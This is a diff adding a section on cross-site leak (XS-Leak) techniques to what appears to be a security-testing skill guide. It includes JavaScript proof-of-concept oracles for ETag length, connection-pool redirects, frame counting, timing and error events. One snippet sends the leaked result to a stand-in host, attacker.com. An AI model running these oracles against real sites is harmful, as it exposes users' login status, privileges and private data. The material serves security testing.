@@ -133,8 +133,153 @@ Produce a finding note with:
 
 Return to the owning [browser-client-security](../../browser-client-security/SKILL.md), then always hand off to [triage validation](../../triage-validation/SKILL.md). Do not expand into full exploitation or user targeting.
 
+## Advanced Techniques (PortSwigger Top 10 2025)
+
+### Cross-Site ETag Length Leak (#6, 2025)
+
+Chains ETag length variation with HTTP 431 navigation failure to build a binary XS-Leak oracle.
+
+**Mechanism:**
+1. Attacker uses CSRF to control part of a response (e.g., reflected parameter that changes body size)
+2. Response size crossing a hex boundary (e.g., 0xFFF → 0x1000) adds one character to the ETag
+3. Longer ETag → larger response headers → triggers HTTP 431 (Request Header Fields Too Large)
+4. Chromium replaces the current `history` entry on 431 instead of adding a new one
+5. `history.length` becomes the binary oracle: unchanged = no size change, changed = size crossed boundary
+
+```javascript
+// PoC concept: ETag length oracle
+const baseline = history.length;
+
+// Frame the target with CSRF payload that changes response size
+const iframe = document.createElement('iframe');
+iframe.src = `https://target.com/page?param=${'A'.repeat(padding)}`;
+document.body.appendChild(iframe);
+
+// After load, check if history.length changed
+setTimeout(() => {
+  if (history.length === baseline) {
+    // 431 triggered → ETag length changed → target condition TRUE
+    fetch('https://attacker.com/leak?result=true');
+  } else {
+    fetch('https://attacker.com/leak?result=false');
+  }
+}, 2000);
+```
+
+**Constraints:**
+- Requires ability to control response size (CSRF to change reflected content)
+- Size must cross a hex boundary to change ETag length by 1 character
+- Chromium-specific (431 history replacement behavior)
+- Requires cross-origin cookies to be sent (SameSite=None or Lax with top-level nav)
+
+### XSS-Leak: Cross-Origin Redirect Oracle (#8, 2025 — Salvatore Abello)
+
+Despite the name, this has nothing to do with XSS. Uses Chromium's connection-pool
+exhaustion plus deterministic host-sorting as a timing oracle to infer cross-origin
+redirect destinations.
+
+**Mechanism:**
+1. Exhaust Chromium's connection pool to target origin (6 connections per host)
+2. Send a request to the target that may redirect to an unknown destination
+3. Chromium's connection-pool prioritization reveals which host the redirect went to
+4. Deterministic host-sorting within the pool creates measurable timing differences
+5. By measuring which connections are released/acquired, infer the redirect destination
+
+```javascript
+// Concept: exhaust connections to target, then detect redirect destination
+const connections = [];
+for (let i = 0; i < 6; i++) {
+  connections.push(fetch(`https://target.com/slow-endpoint?${i}`, {
+    mode: 'no-cors',
+    credentials: 'include'
+  }));
+}
+
+// Now send the request that might redirect
+const start = performance.now();
+fetch('https://target.com/redirect-endpoint', {
+  mode: 'no-cors',
+  credentials: 'include'
+}).then(() => {
+  const elapsed = performance.now() - start;
+  // Timing reveals whether redirect went to subdomain A vs B
+  // because connection pool behavior differs by destination host
+});
+```
+
+**What it leaks:**
+- Redirect destinations (including subdomain) for authenticated users
+- Login status (redirect to login vs dashboard)
+- Authorization level (redirect to /admin vs /user)
+- A/B test group membership
+- Geographic or locale-based routing
+
+### Frame Counting Oracle
+
+```javascript
+// Different page states render different numbers of iframes
+const w = window.open('https://target.com/search?q=known_term');
+setTimeout(() => {
+  const frameCount = w.frames.length;
+  // 0 frames = no results, 1+ frames = results found
+  // Leaks whether a search term matches private data
+}, 1000);
+```
+
+### Performance API Timing Oracle
+
+```javascript
+// Use PerformanceObserver to detect cross-origin resource sizes
+const observer = new PerformanceObserver((list) => {
+  for (const entry of list.getEntries()) {
+    // transferSize is 0 for cross-origin, but duration differs
+    if (entry.duration > threshold) {
+      // Large response = authenticated (more data)
+    } else {
+      // Small response = not authenticated (error/redirect)
+    }
+  }
+});
+observer.observe({ type: 'resource', buffered: true });
+
+// Trigger the cross-origin request
+const img = new Image();
+img.src = 'https://target.com/api/private-data';
+```
+
+### Error-Based Type Oracles
+
+```javascript
+// Script tag: onerror if response is not valid JS
+const s = document.createElement('script');
+s.src = 'https://target.com/api/users/me';
+s.onload = () => { /* 200 JSON response (not valid JS) but loaded */ };
+s.onerror = () => { /* 403/401 or CORS blocked */ };
+document.body.appendChild(s);
+
+// Image tag: onerror if response is not valid image
+const img = new Image();
+img.src = 'https://target.com/admin/dashboard';
+img.onload = () => { /* Target returned image content */ };
+img.onerror = () => { /* Target returned non-image (HTML) = user IS admin */ };
+```
+
+### Severity Assessment
+
+| Finding | Severity |
+|---|---|
+| XS-Leak → login status detection | Low-Medium |
+| XS-Leak → search result inference (private data) | Medium |
+| XS-Leak → email/username enumeration | Medium |
+| XS-Leak → redirect destination leak (auth level) | Medium-High |
+| XS-Leak → cross-origin data extraction (bit-by-bit) | High |
+| XS-Leak → combined with CSRF for state manipulation | High |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - XS-Leaks Wiki: https://xsleaks.dev/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- PortSwigger Top 10 2025 #6: Cross-Site ETag Length Leak (arkark_)
+- PortSwigger Top 10 2025 #8: XSS-Leak Cross-Origin Redirect Oracle (Salvatore Abello)
+- MDN Web Docs: Cross-site leaks (XS-Leaks)
